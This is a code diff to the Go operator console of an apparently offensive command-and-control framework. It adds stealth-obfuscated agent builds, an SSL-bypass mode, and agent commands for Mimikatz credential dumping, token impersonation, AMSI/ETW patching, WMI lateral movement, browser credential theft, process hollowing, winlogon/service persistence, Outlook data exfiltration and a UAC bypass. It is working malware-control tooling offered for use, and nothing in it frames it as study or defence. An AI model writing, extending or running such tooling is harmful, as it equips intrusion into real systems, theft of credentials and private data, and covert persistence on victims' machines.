@@ -1,11 +1,9 @@
 package cli
 
 import (
-	"bytes"
 	"encoding/json"
 	"fmt"
 	"log"
-	"net/http"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -30,6 +28,9 @@ type BuildConfig struct {
 	Encryption string
 	Key        string
 	Output     string
+	Stealth    string
+	AgentToken string // Fix #1: must match KK_AGENT_TOKEN on C2 server
+	Lab        bool   // Fix #5: enables SSL bypass feature in agent
 }
 
 func NewBuildConfig() *BuildConfig {
@@ -38,6 +39,9 @@ func NewBuildConfig() *BuildConfig {
 		Encryption: "aes",
 		Key:        "",
 		Output:     "agent",
+		Stealth:    "1", // Task #28: Default to standalone obfuscated
+		AgentToken: "",
+		Lab:        true, // Default to lab mode for UX
 	}
 }
 
@@ -55,6 +59,10 @@ type Console struct {
 
 	waiting    bool
 	spinnerIdx int
+}
+
+func (c *Console) SetInitialPort(p int) {
+	c.c2Port = p
 }
 
 // NewConsole creates the unified dashboard.
@@ -196,16 +204,23 @@ func (c *Console) handleBuild(line string) {
   -------                            -----------
   set target <windows|linux|macos>   Set target platform
   set tunnel <url>                   Set C2 URL (tunnel endpoint)
+  set token <agent_token>            Set agent auth token (from C2 log / KK_AGENT_TOKEN)
   set encryption <xor|aes>           Set encryption method
-  set key <string>                   Set encryption key (hex)
+  set key <string>                   Set encryption key (hex, auto-generated if empty)
   set output <filename>              Set output binary name
+  set stealth <0-4>                  Set multi-layer stealth level (Windows only)
+  set lab <on|off>                   Enable/disable SSL bypass (for ngrok/self-signed certs)
   show config                        Display current build configuration
   build                              Compile agent with current config
   back                               Return to main mode
   help                               Show this help message`)
 
-	case cmd == "set" && len(parts) >= 3:
-		c.buildSet(parts[1], strings.Join(parts[2:], " "))
+	case cmd == "set":
+		if len(parts) < 3 {
+			fmt.Printf("[-] Usage: set <key> <value>\n[*] Hint: Type 'show config' to see current values.\n")
+		} else {
+			c.buildSet(parts[1], strings.Join(parts[2:], " "))
+		}
 
 	case line == "show config":
 		c.buildShowConfig()
@@ -234,6 +249,10 @@ func (c *Console) buildSet(key, value string) {
 	case "tunnel":
 		c.buildCfg.Tunnel = value
 		fmt.Printf("[+] Tunnel set to: %s\n", value)
+	case "token":
+		// Fix #1: operator sets the agent token manually, or it auto-reads from c2.log
+		c.buildCfg.AgentToken = value
+		fmt.Printf("[+] Agent token set.\n")
 	case "encryption":
 		if value != "aes" && value != "xor" {
 			fmt.Println("[-] Valid encryption modes: aes, xor")
@@ -242,11 +261,48 @@ func (c *Console) buildSet(key, value string) {
 		c.buildCfg.Encryption = value
 		fmt.Printf("[+] Encryption set to: %s\n", value)
 	case "key":
-		c.buildCfg.Key = value
+		if value == "" {
+			c.buildCfg.Key = ""
+			fmt.Println("[+] Key cleared. It will be auto-generated at build time.")
+			return
+		}
+		// Validation: Must be 64-char hex
+		v := strings.TrimSpace(value)
+		isHex := true
+		if len(v) != 64 {
+			isHex = false
+		} else {
+			for _, r := range v {
+				if !((r >= '0' && r <= '9') || (r >= 'a' && r <= 'f') || (r >= 'A' && r <= 'F')) {
+					isHex = false
+					break
+				}
+			}
+		}
+
+		if !isHex {
+			fmt.Printf("[-] Invalid key: \"%s\"\n", v)
+			fmt.Println("    Key must be exactly 64 hex characters (32 bytes).")
+			fmt.Println("    Leave it empty to auto-generate a secure random key.")
+			return
+		}
+		c.buildCfg.Key = strings.ToLower(v)
 		fmt.Printf("[+] Key set.\n")
 	case "output":
 		c.buildCfg.Output = value
 		fmt.Printf("[+] Output set to: %s\n", value)
+	case "stealth":
+		c.buildCfg.Stealth = value
+		fmt.Printf("[+] Stealth level set to: %s\n", value)
+	case "lab":
+		// Fix #5: enable SSL bypass feature for lab/tunnel environments
+		if value == "on" || value == "true" || value == "1" {
+			c.buildCfg.Lab = true
+			fmt.Println("[+] Lab mode ENABLED (SSL cert bypass active in agent).")
+		} else {
+			c.buildCfg.Lab = false
+			fmt.Println("[+] Lab mode DISABLED (SSL validation enforced in agent).")
+		}
 	default:
 		fmt.Printf("[-] Unknown setting: %s\n", key)
 	}
@@ -261,7 +317,16 @@ func (c *Console) buildShowConfig() {
 
 	keyDisplay := c.buildCfg.Key
 	if keyDisplay == "" {
-		keyDisplay = "auto-generated"
+		keyDisplay = "(auto-generated at build time)"
+	}
+
+	tokenDisplay := c.buildCfg.AgentToken
+	if tokenDisplay == "" {
+		tokenDisplay = "(auto-read from c2.log at build time)"
+	} else if c.c2Mode != nil && c.c2Mode.httpSrv != nil {
+		tokenDisplay = tokenDisplay[:8] + "... (auto-filled from active session)"
+	} else {
+		tokenDisplay = tokenDisplay[:8] + "..."
 	}
 
 	fmt.Printf(`
@@ -269,10 +334,13 @@ func (c *Console) buildShowConfig() {
   --------------------
   Target:      %s
   Tunnel:      %s
+  Token:       %s
   Encryption:  %s
   Key:         %s
+  Stealth:     %s
+  Lab Mode:    %v
   Output:      %s%s
-`, c.buildCfg.Target, c.buildCfg.Tunnel, c.buildCfg.Encryption, keyDisplay, c.buildCfg.Output, ext)
+`, c.buildCfg.Target, c.buildCfg.Tunnel, tokenDisplay, c.buildCfg.Encryption, keyDisplay, c.buildCfg.Stealth, c.buildCfg.Lab, c.buildCfg.Output, ext)
 }
 
 func (c *Console) buildAgent() {
@@ -281,95 +349,91 @@ func (c *Console) buildAgent() {
 		return
 	}
 
-	agentDir := filepath.Join(c.projectRoot, "agent")
-	configPath := filepath.Join(agentDir, "src", "config.rs")
-	distDir := filepath.Join(c.projectRoot, "dist")
-
-	triple := ""
-	ext := ""
-	switch c.buildCfg.Target {
-	case "windows":
-		triple = "x86_64-pc-windows-gnu"
-		ext = ".exe"
-	case "linux":
-		triple = "x86_64-unknown-linux-gnu"
-	case "macos":
-		triple = "x86_64-apple-darwin"
+	// Fix #1: Resolve agent token — use manually set token, then try c2.log, then env var
+	agentToken := c.buildCfg.AgentToken
+	if agentToken == "" && c.c2Mode != nil && c.c2Mode.operatorToken != "" {
+		// Task #17: Auto-discovery from in-process server
+		// We can't directly access private operatorToken easily if it was private,
+		// but since it's in the same package we can, or better, we set it in c.buildCfg.AgentToken in mode_c2.go
+		agentToken = c.buildCfg.AgentToken
 	}
-
-	encKey := c.buildCfg.Key
-	if encKey == "" {
-		seed := time.Now().UnixNano()
-		keyBytes := make([]byte, 32)
-		for i := range keyBytes {
-			keyBytes[i] = byte((seed >> (int64(i) % 8)) & 0xFF)
-			seed = seed*6364136223846793005 + 1
-		}
-		for _, b := range keyBytes {
-			encKey += fmt.Sprintf("%02x", b)
-		}
-		fmt.Printf("[+] Generated encryption key: %s\n", encKey)
+	if agentToken == "" {
+		agentToken = parseAgentTokenFromLog("c2.log")
 	}
-
-	fmt.Println("[*] Patching agent configuration...")
-	configData, err := os.ReadFile(configPath)
-	if err != nil {
-		fmt.Printf("[!] Failed to read config: %v\n", err)
-		return
+	if agentToken == "" {
+		agentToken = os.Getenv("KK_AGENT_TOKEN")
 	}
-	original := string(configData)
-
-	patched := strings.Replace(original, "{{C2_URL}}", c.buildCfg.Tunnel, 1)
-	patched = strings.Replace(patched, "{{ENCRYPTION_MODE}}", c.buildCfg.Encryption, 1)
-	patched = strings.Replace(patched, "{{ENCRYPTION_KEY}}", encKey, 1)
-
-	if err := os.WriteFile(configPath, []byte(patched), 0644); err != nil {
-		fmt.Printf("[!] Failed to patch config: %v\n", err)
+	if agentToken == "" {
+		fmt.Println("[-] Agent token is required.")
+		fmt.Println("[*] Options:")
+		fmt.Println("    1. Run 'start c2' first, then run 'build' — token auto-read from c2.log")
+		fmt.Println("    2. Set manually: set token <token_from_c2_log>")
+		fmt.Println("    3. Set env var: export KK_AGENT_TOKEN=<token>")
 		return
 	}
 
-	fmt.Printf("[*] Ensuring Rust target: %s\n", triple)
-	exec.Command("rustup", "target", "add", triple).Run()
+	builderDir := filepath.Join(c.projectRoot, "builder")
 
-	fmt.Printf("[*] Building agent for %s (%s)... ", c.buildCfg.Target, triple)
-	buildCmd := exec.Command("cargo", "build", "--release", "--target", triple)
-	buildCmd.Dir = agentDir
+	fmt.Printf("[*] Launching Stealth Builder for target: %s...\n", c.buildCfg.Target)
 
-	// Force static linking for windows-gnu to avoid missing DLL errors
-	if c.buildCfg.Target == "windows" {
-		buildCmd.Env = append(os.Environ(), "RUSTFLAGS=-C link-args=-static")
+	args := []string{"run", "--release", "--manifest-path", filepath.Join(builderDir, "Cargo.toml"), "--",
+		"--c2-url", c.buildCfg.Tunnel,
+		"--target", c.buildCfg.Target,
+		"--agent-token", agentToken, // Fix #1: pass agent token to builder
+		"--encryption", c.buildCfg.Encryption,
+		"--output", c.buildCfg.Output,
 	}
 
-	var outBuf bytes.Buffer
-	buildCmd.Stdout = &outBuf
-	buildCmd.Stderr = &outBuf
+	if c.buildCfg.Stealth != "" {
+		args = append(args, "--stealth-level", c.buildCfg.Stealth)
+	} else {
+		args = append(args, "--stealth-level", "0")
+	}
+
+	if c.buildCfg.Key != "" {
+		args = append(args, "--key", c.buildCfg.Key)
+	}
+
+	// Fix #5: Pass --lab to builder when lab mode is enabled
+	if c.buildCfg.Lab {
+		args = append(args, "--lab")
+		fmt.Println("[*] Lab mode: SSL cert bypass enabled in agent.")
+	}
+
+	buildCmd := exec.Command("cargo", args...)
+	buildCmd.Dir = builderDir
+	buildCmd.Stdout = os.Stdout
+	buildCmd.Stderr = os.Stderr
 
 	buildErr := buildCmd.Run()
 
-	os.WriteFile(configPath, []byte(original), 0644)
-
 	if buildErr != nil {
-		fmt.Println("FAILED")
-		fmt.Printf("[!] Build failed with output:\n%s\n", outBuf.String())
+		fmt.Println("[-] Build failed. Check the logs above.")
 		return
 	}
-	fmt.Println("DONE")
 
-	os.MkdirAll(distDir, 0755)
-	srcBin := filepath.Join(agentDir, "target", triple, "release", "kernelkult-agent"+ext)
-	dstBin := filepath.Join(distDir, c.buildCfg.Output+ext)
+	fmt.Println("[+] Build process completed via builder.")
+}
 
-	data, err := os.ReadFile(srcBin)
+// parseAgentTokenFromLog reads the agent token printed to c2.log at server startup.
+func parseAgentTokenFromLog(logPath string) string {
+	data, err := os.ReadFile(logPath)
 	if err != nil {
-		fmt.Printf("[!] Binary not found: %v\n", err)
-		return
+		return ""
 	}
-	if err := os.WriteFile(dstBin, data, 0755); err != nil {
-		fmt.Printf("[!] Failed to write output: %v\n", err)
-		return
+	prefix := "Agent Token    (KK_AGENT_TOKEN):    "
+	for _, line := range strings.Split(string(data), "\n") {
+		if strings.Contains(line, prefix) {
+			parts := strings.SplitN(line, prefix, 2)
+			if len(parts) == 2 {
+				tok := strings.TrimSpace(parts[1])
+				if len(tok) == 64 {
+					return tok
+				}
+			}
+		}
 	}
-
-	fmt.Printf("[+] Build successful: %s\n", dstBin)
+	return ""
 }
 
 // ========================================================
@@ -386,27 +450,29 @@ func (c *Console) handleAgent(line string) {
 	switch {
 	case line == "help" || line == "?":
 		fmt.Println(`
-  SPECIAL COMMANDS (handled locally):
-  -------                              -----------
-  exfil <remote_path>                  Exfiltrate file from target
-  upload <local> <remote>              Upload file to target
-  delete agent                         Remove agent and self-destruct
-  encrypt <path>                       Encrypt file on target
-  pivot check                          Scan target subnet for hosts
-  set pivot <ip>                       Set pivot target for lateral movement
   back                                 Return to C2 mode
+  mimikatz <command>                   Execute Mimikatz command
+  token <list|impersonate|run>         Token manipulation module
+  bypass <amsi|etw|all>                Evasion/Patching module
+  wmi exec <targ> <user> <pass> <cmd>  WMI lateral movement
+  browser <all|chrome|firefox>         Browser credential theft
+  hollow <pid> <payload>               Process hollowing
+  persist <type> <path>                Persistence (winlogon/service)
+  recon <applocker|asr|wsc>            Host reconnaissance
+  outlook <contacts|emails>            EXfiltrate Outlook data
+  screen capture                       Desktop screenshot
+  uac                                  Bypass UAC (Fodhelper)
   help                                 Show this help
 
   All other input is forwarded as a shell command to the agent.`)
 
 	case cmd == "back" || cmd == "exit":
-		// Close shell session via HTTP API
+		// Close shell session via authenticated admin push
 		c2URL := fmt.Sprintf("http://127.0.0.1:%d/admin/shell/push", c.c2Port)
-		body, _ := json.Marshal(map[string]string{
+		c.c2Mode.adminPost(c2URL, map[string]string{
 			"agent_id": c.activeAgent,
-			"cmd":      "exit",
+			"cmd":      "terminate_shell",
 		})
-		http.Post(c2URL, "application/json", bytes.NewBuffer(body))
 
 		fmt.Println("[*] Returning to C2 mode.")
 		c.waiting = false
@@ -510,6 +576,38 @@ func (c *Console) handleAgent(line string) {
 				finalCmd = line
 			}
 
+		case "mimikatz":
+			mimiCmd := strings.TrimSpace(strings.TrimPrefix(trimmedLine, "mimikatz"))
+			if mimiCmd == "" {
+				fmt.Println("[!] Usage: mimikatz <command>")
+				return
+			}
+			fmt.Printf("[*] Executing: Mimikatz (%s)\n", mimiCmd)
+			meta, _ := json.Marshal(map[string]interface{}{
+				"type": "mimikatz",
+				"args": mimiCmd,
+			})
+			finalCmd = string(meta)
+
+		case "token", "bypass", "wmi", "browser", "hollow", "persist", "recon", "outlook", "screen", "uac":
+			args := strings.TrimSpace(strings.TrimPrefix(trimmedLine, cmdName))
+
+			// Fix #47: Smart Argument Handling for Persistence
+			if cmdName == "persist" {
+				pArgs := strings.Fields(args)
+				if len(pArgs) == 1 && (pArgs[0] == "service" || pArgs[0] == "winlogon") {
+					args = args + " C:\\Users\\Public\\kernel_core.exe"
+					fmt.Printf("[*] Auto-appending default payload path: %s\n", args)
+				}
+			}
+
+			fmt.Printf("[*] Ritual Initiated: %s (%s)\n", cmdName, args)
+			meta, _ := json.Marshal(map[string]interface{}{
+				"type": cmdName,
+				"args": args,
+			})
+			finalCmd = string(meta)
+
 		case "set":
 			if len(parts) >= 3 && parts[1] == "pivot" {
 				fmt.Printf("[*] Setting lateral pivot target: %s\n", parts[2])
@@ -532,11 +630,11 @@ func (c *Console) handleAgent(line string) {
 
 		c.waiting = true // Always wait for activity after sending
 		c2URL := fmt.Sprintf("http://127.0.0.1:%d/admin/shell/push", c.c2Port)
-		body, _ := json.Marshal(map[string]string{
+		// Fix #1: use authenticated adminPost for operator shell push
+		c.c2Mode.adminPost(c2URL, map[string]string{
 			"agent_id": c.activeAgent,
 			"cmd":      finalCmd,
 		})
-		http.Post(c2URL, "application/json", bytes.NewBuffer(body))
 	}
 }
 
@@ -552,13 +650,17 @@ func (c *Console) pullShellOutput() {
 		// Handle spinner if waiting
 		if c.waiting {
 			c.spinnerIdx = (c.spinnerIdx + 1) % len(spinnerFrames)
-			// Print spinner on a fresh line if we just started waiting
-			// or just overwrite the line if we can.
-			fmt.Printf("\r\x1b[2K%s [*] Waiting cmd response... ", spinnerFrames[c.spinnerIdx])
+			msg := "Waiting cmd response..."
+			if c.mode == ModeAgent && c.activeAgent != "" {
+				// We haven't received any output yet
+				msg = "Waiting for agent heartbeat..."
+			}
+			fmt.Printf("\r\x1b[2K%s [*] %s ", spinnerFrames[c.spinnerIdx], msg)
 		}
 
 		pullURL := fmt.Sprintf("http://127.0.0.1:%d/admin/shell/pull?agent=%s", c.c2Port, c.activeAgent)
-		resp, err := http.Get(pullURL)
+		// Fix #1: use authenticated adminGet for shell output poll
+		resp, err := c.c2Mode.adminGet(pullURL)
 		if err == nil && resp.StatusCode == 200 {
 			var result struct {
 				Output []string `json:"output"`
